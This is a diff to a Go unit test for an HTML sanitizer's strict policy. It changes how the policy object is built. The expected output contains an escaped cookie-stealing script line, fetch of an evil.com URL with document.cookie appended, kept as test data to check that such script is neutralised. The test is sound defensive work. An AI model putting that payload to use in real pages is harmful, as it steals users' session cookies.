@@ -9,7 +9,7 @@ import (
 
 func TestStrict(t *testing.T) {
 	tst.Go(t)
-	ugcp := policies.Strict()
+	ugcp := tst.Do(policies.Strict().Build())(t)
 	got := ugcp.SanitizeString(inMisc)
 	want := `This is safe bold text
 fetch(&#39;http://evil.com/log?c=&#39; + document.cookie);
